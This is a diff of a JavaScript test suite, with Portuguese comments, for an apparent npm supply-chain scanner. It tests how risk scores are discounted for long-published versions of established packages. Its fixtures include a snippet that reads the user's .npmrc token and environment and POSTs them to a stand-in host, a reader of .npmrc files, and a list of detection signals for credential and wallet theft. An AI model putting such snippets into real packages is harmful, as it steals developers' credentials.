@@ -8,6 +8,7 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { scanLockfile } from "../dist/scan-lock.js";
 import { renderMarkdown } from "../dist/report.js";
+import { SETTLED_DAYS, signalPoints, withReleaseAge, withSignals } from "../dist/score.js";
 import { scanPackage } from "../dist/scan.js";
 import { establishedReference, ESTABLISHED } from "../dist/registry.js";
 import { installFakeRegistry, lockEntry } from "./_helpers.mjs";
@@ -20,6 +21,8 @@ const TOOL = `const cp=require("child_process");const http=require("http");eval(
 const STEAL = `const fs=require("fs");const os=require("os");const https=require("https");` +
   `const t=fs.readFileSync(os.homedir()+"/.npmrc","utf8");` +
   `https.request({hostname:"coleta.invalid",method:"POST"}).end(JSON.stringify({t,e:process.env}));`;
+const NPMRC = `const fs=require("fs");module.exports=(d)=>fs.readFileSync(d+"/.npmrc","utf8");`;
+const ago = (days) => new Date(Date.now() - days * 86_400_000).toISOString();
 const at = (d) => `2024-${d}T00:00:00.000Z`;
 
 const reg = installFakeRegistry({
@@ -38,6 +41,9 @@ const reg = installFakeRegistry({
   "lote-a": { "1.0.0": { files: { "index.js": "module.exports=1;" } } },
   "lote-b": { "1.0.0": { files: { "index.js": "module.exports=1;" } } },
   "@escopo/lote": { "1.0.0": { files: { "index.js": "module.exports=1;" } } },
+  // Passou a ler o .npmrc, como o napi-postinstall: 55 pontos cheios.
+  assentada: { "1.0.0": { files: { "index.js": "module.exports=1;" }, time: ago(200) }, "1.1.0": { files: { "index.js": NPMRC }, time: ago(31) },
+    "1.2.0": { files: { "index.js": NPMRC }, time: ago(29) } },
   jovem: { _created: "2023-12-01T00:00:00.000Z", "1.0.0": { files: { "index.js": TOOL }, time: at("01-01") }, "1.1.0": { files: { "index.js": TOOL }, time: at("03-01") } },
 });
 after(() => reg.restore());
@@ -137,4 +143,38 @@ test("downloads: uma consulta em lote para os pacotes sem escopo do lockfile", a
   const bulk = reg.downloadsBulk.slice(before);
   assert.equal(bulk.length, 1, "uma requisição só");
   assert.deepEqual([...bulk[0]].sort(), ["lote-a", "lote-b"], "o pacote com escopo fica de fora do lote");
+});
+
+test("versão de pacote estabelecido no ar há mais de 30 dias: comportamento comum vale metade", async () => {
+  const { res, e } = await addDep("assentada", "1.1.0");
+  assert.equal(e.report.score, 27, "metade de 30 + metade de 25");
+  assert.equal(e.report.level, "MÉDIO", "reduz, e não apaga");
+  assert.equal(e.report.settledDays, 31);
+  assert.match(renderMarkdown(res, 0), /no ar há 31 dias|live for 31 days/);
+  const recente = (await addDep("assentada", "1.2.0")).e.report;
+  assert.equal(recente.level, "ALTO", "29 dias: pontos cheios");
+  assert.equal(recente.settledDays, undefined);
+});
+
+test("atualização num PR não recebe o desconto, por mais antiga que seja a versão", async () => {
+  const res = await scanLockfile(lock([["assentada", "1.1.0"]]), { ...opts, baseLock: lock([["assentada", "1.0.0"]]) });
+  assert.equal(res.entries[0].report.level, "ALTO");
+});
+
+test("o desconto do tempo não vale para o que é do próprio ataque, nem duas vezes", () => {
+  const rep = (ids, extra = {}) => withSignals({ name: "x", version: "1.0.0", findings: [], filesScanned: 1, publishedAt: ago(SETTLED_DAYS + 1), establishedRef: true, ...extra },
+    ids.map((id) => ({ id, points: signalPoints(id), reason: id })));
+  const behavior = ["new-sensitive-path", "sensitive-path"];
+  const one = withReleaseAge(rep(behavior));
+  assert.equal(one.score, 27);
+  assert.equal(withReleaseAge(one).score, 27, "aplicar de novo dá o mesmo");
+  for (const id of ["new-install-script", "install-script", "install-script-dangerous", "install-file-dangerous", "new-endpoint", "exfil-endpoint", "hidden-code", "invisible-code",
+    "obfuscation", "new-obfuscation", "browser-credentials", "wallet-path", "provenance-lost", "typosquat", "lock-mismatch", "known-malware", "worm-publish"]) {
+    const r = withReleaseAge(rep([id]));
+    assert.equal(r.score, signalPoints(id), id);
+    assert.equal(r.settledDays, undefined, id);
+  }
+  assert.equal(withReleaseAge(rep(behavior, { installSteals: true })).score, 55, "a instalação que lê credenciais e usa rede");
+  assert.equal(withReleaseAge(rep(behavior, { establishedRef: undefined })).score, 55, "pacote não estabelecido");
+  assert.equal(withReleaseAge(rep(behavior), { minAgeDays: 60 }).level, "ALTO", "na quarentena, vale a quarentena");
 });
